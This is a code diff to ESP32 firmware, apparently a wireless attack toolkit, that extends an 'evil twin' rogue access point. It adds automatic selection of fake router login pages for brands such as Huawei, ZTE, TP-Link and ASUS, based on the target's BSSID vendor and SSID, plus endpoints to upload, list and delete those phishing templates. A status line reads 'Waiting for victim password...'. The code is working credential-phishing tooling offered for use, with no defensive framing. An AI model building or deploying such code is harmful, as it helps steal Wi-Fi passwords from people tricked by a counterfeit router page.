@@ -4689,6 +4689,108 @@ static esp_err_t cyber_prank_status_handler(httpd_req_t *req) {
     return send_json(req, r);
 }
 
+static bool et_tpl_valid_name(const char *n) {
+    if (!n || !n[0] || strlen(n) > 24) return false;
+    for (const char *c = n; *c; c++) {
+        if (!((*c >= 'a' && *c <= 'z') || (*c >= '0' && *c <= '9') || *c == '_')) return false;
+    }
+    return true;
+}
+
+static bool et_tpl_exists(const char *name) {
+    char path[64];
+    snprintf(path, sizeof(path), "/littlefs/tpl_%s.html", name);
+    return access(path, F_OK) == 0;
+}
+
+/* Auto-detect: OUI vendor + SSID hints, lekin SIRF tab brand template jab file mojood ho */
+static const char *et_pick_template(const uint8_t bssid[6], const char *ssid, const char *want) {
+    static char chosen[32];
+    snprintf(chosen, sizeof(chosen), "generic");
+    if (want && want[0] && strcmp(want, "auto") != 0) {
+        if (et_tpl_valid_name(want) && et_tpl_exists(want)) snprintf(chosen, sizeof(chosen), "%s", want);
+        return chosen;
+    }
+    const char *vendor = oui_vendor_lookup(bssid);
+    if (vendor && vendor[0]) {
+        if (strcmp(vendor, "Huawei") == 0 && et_tpl_exists("huawei")) { snprintf(chosen, sizeof(chosen), "huawei"); return chosen; }
+        if (strcmp(vendor, "ZTE") == 0 && et_tpl_exists("zte")) { snprintf(chosen, sizeof(chosen), "zte"); return chosen; }
+        if (strcmp(vendor, "TP-Link") == 0 && et_tpl_exists("tplink")) { snprintf(chosen, sizeof(chosen), "tplink"); return chosen; }
+        if (strcmp(vendor, "ASUS") == 0 && et_tpl_exists("asus")) { snprintf(chosen, sizeof(chosen), "asus"); return chosen; }
+    }
+    if (ssid) {
+        if ((strstr(ssid, "CMCC") || strstr(ssid, "China Mobile")) && et_tpl_exists("chinamobile")) { snprintf(chosen, sizeof(chosen), "chinamobile"); return chosen; }
+        if ((strstr(ssid, "VSOL") || strstr(ssid, "V-SOL")) && et_tpl_exists("vsol")) { snprintf(chosen, sizeof(chosen), "vsol"); return chosen; }
+        if ((strstr(ssid, "HUAWEI") || strstr(ssid, "HG") || strstr(ssid, "EchoLife")) && et_tpl_exists("huawei")) { snprintf(chosen, sizeof(chosen), "huawei"); return chosen; }
+        if ((strstr(ssid, "ZTE")) && et_tpl_exists("zte")) { snprintf(chosen, sizeof(chosen), "zte"); return chosen; }
+    }
+    return chosen;
+}
+
+static esp_err_t et_tpl_list_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    cJSON *r = cJSON_CreateObject();
+    cJSON *arr = cJSON_CreateArray();
+    static const char *names[] = {"generic","huawei","zte","tplink","asus","vsol","chinamobile"};
+    for (size_t i = 0; i < sizeof(names)/sizeof(names[0]); i++) {
+        char path[64];
+        snprintf(path, sizeof(path), "/littlefs/tpl_%s.html", names[i]);
+        FILE *f = fopen(path, "rb");
+        if (f) {
+            fseek(f, 0, SEEK_END); long sz = ftell(f); fclose(f);
+            cJSON *o = cJSON_CreateObject();
+            cJSON_AddStringToObject(o, "name", names[i]);
+            cJSON_AddNumberToObject(o, "size", (double)sz);
+            cJSON_AddItemToArray(arr, o);
+        }
+    }
+    cJSON_AddItemToObject(r, "templates", arr);
+    return send_json(req, r);
+}
+
+static esp_err_t et_tpl_upload_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    char name[32] = {0};
+    if (httpd_req_get_url_query_str(req, name, sizeof(name)) == ESP_OK) {
+        char val[32];
+        if (httpd_query_key_value(name, "name", val, sizeof(val)) == ESP_OK) snprintf(name, sizeof(name), "%s", val);
+        else name[0] = 0;
+    }
+    if (!et_tpl_valid_name(name)) return send_result(req, false, "name required (a-z0-9_, max 24)");
+    if (req->content_len <= 0 || req->content_len > 20000) return send_result(req, false, "template size 1-20KB");
+    char path[64];
+    snprintf(path, sizeof(path), "/littlefs/tpl_%s.html", name);
+    FILE *f = fopen(path, "wb");
+    if (!f) return send_result(req, false, "fopen failed");
+    char buf[1024]; int remaining = req->content_len;
+    while (remaining > 0) {
+        int to_read = remaining > (int)sizeof(buf) ? (int)sizeof(buf) : remaining;
+        int n = httpd_req_recv(req, buf, to_read);
+        if (n <= 0) { fclose(f); return send_result(req, false, "recv failed"); }
+        fwrite(buf, 1, n, f); remaining -= n;
+    }
+    fclose(f);
+    ESP_LOGI(TAG, "ET template uploaded: %s (%d bytes)", name, req->content_len);
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t et_tpl_delete_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    char q[64] = {0};
+    if (httpd_req_get_url_query_str(req, q, sizeof(q)) == ESP_OK) {
+        char val[32];
+        if (httpd_query_key_value(q, "name", val, sizeof(val)) == ESP_OK) {
+            if (!et_tpl_valid_name(val)) return send_result(req, false, "bad name");
+            if (strcmp(val, "generic") == 0) return send_result(req, false, "generic cannot be deleted");
+            char path[64];
+            snprintf(path, sizeof(path), "/littlefs/tpl_%s.html", val);
+            if (remove(path) == 0) return send_result(req, true, NULL);
+            return send_result(req, false, "not found");
+        }
+    }
+    return send_result(req, false, "name required");
+}
+
 static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
     if (!cyber_session_ok(req)) return require_session_api(req);
     char buf[256];
@@ -4698,6 +4800,7 @@ static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
     cJSON *ssid = cJSON_GetObjectItem(j, "ssid");
     cJSON *bssid = cJSON_GetObjectItem(j, "bssid");
     cJSON *ch = cJSON_GetObjectItem(j, "channel");
+    cJSON *tpl = cJSON_GetObjectItem(j, "template");
     if (!cJSON_IsString(ssid) || !ssid->valuestring[0] || strlen(ssid->valuestring) > 32) {
         cJSON_Delete(j); return send_result(req, false, "ssid required (hidden SSID not supported)");
     }
@@ -4722,11 +4825,14 @@ static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
     snprintf(s_et_ssid, sizeof(s_et_ssid), "%.32s", ssid->valuestring);
     for (int i = 0; i < 6; i++) s_et_bssid[i] = (uint8_t)b[i];
     s_et_channel = (uint8_t)channel;
+    const char *want_tpl = (cJSON_IsString(tpl) && tpl->valuestring[0]) ? tpl->valuestring : NULL;
+    const char *picked = et_pick_template(s_et_bssid, s_et_ssid, want_tpl);
     cJSON_Delete(j);
 
     s_et_verify_state = 0;
     s_et_verify_pass[0] = 0;
-    snprintf(s_et_template_path, sizeof(s_et_template_path), "/littlefs/tpl_generic.html");
+    snprintf(s_et_template_path, sizeof(s_et_template_path), "/littlefs/tpl_%s.html", picked);
+    ESP_LOGI(TAG, "ET template: %s", picked);
     snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Waiting for victim password...");
     s_et_cap_count = 0;
     s_et_clients = 0;
@@ -5749,6 +5855,9 @@ static void start_webserver(void) {
         {.uri = "/api/cyber/et/start", .method = HTTP_POST, .handler = cyber_et_start_handler},
         {.uri = "/api/cyber/et/stop",  .method = HTTP_POST, .handler = cyber_et_stop_handler},
         {.uri = "/api/cyber/et/status",.method = HTTP_GET,  .handler = cyber_et_status_handler},
+        {.uri = "/api/cyber/et/tpls",  .method = HTTP_GET,  .handler = et_tpl_list_handler},
+        {.uri = "/api/cyber/et/tpl",   .method = HTTP_POST, .handler = et_tpl_upload_handler},
+        {.uri = "/api/cyber/et/tpl",   .method = HTTP_DELETE,.handler = et_tpl_delete_handler},
         {.uri = "/et/portal",          .method = HTTP_GET,  .handler = et_portal_get_handler},
         {.uri = "/et/submit",          .method = HTTP_POST, .handler = et_submit_post_handler},
         {.uri = "/*",                  .method = HTTP_GET,  .handler = et_catchall_get_handler},
